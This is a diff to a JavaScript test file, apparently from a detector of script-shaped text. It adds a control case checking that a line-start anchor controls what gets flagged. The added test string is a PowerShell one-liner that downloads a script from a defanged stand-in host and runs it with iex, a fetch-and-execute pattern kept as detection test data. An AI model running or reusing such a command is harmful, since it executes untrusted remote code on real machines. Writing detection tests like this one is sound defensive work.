@@ -628,4 +628,10 @@ test('T-1190 control: prose mentioning [System.Net] mid-sentence, or a bare acce
   var b = '[System.Net.ServicePointManager]::SecurityProtocol = [System.Net.SecurityProtocolType]::Tls12 and then the rest of this note is about hardening guidance for admins of the estate.';
   assert.ok(b.length > 120 && b.length <= 300);
   assert.equal(untypedOf(b), 0);
+  /* T-1190 review r1 (Axis 2, 1): the accessor must START the line. This one carries the
+     accessor and a download call and is script-shaped, but opens on a variable, so only
+     the anchor keeps it out; dropping the `^` turns this assertion red. */
+  var c = "$p = 3072; [Net.ServicePointManager]::SecurityProtocol = $p; iex (Invoke-RestMethod -Uri 'hxxps://stage.example.invalid/a/run_bg.ps1' -Headers @{'X' = '1'}); Start-Sleep 5";
+  assert.ok(c.length > 120 && c.length <= 300);
+  assert.equal(untypedOf(c), 0);
 });
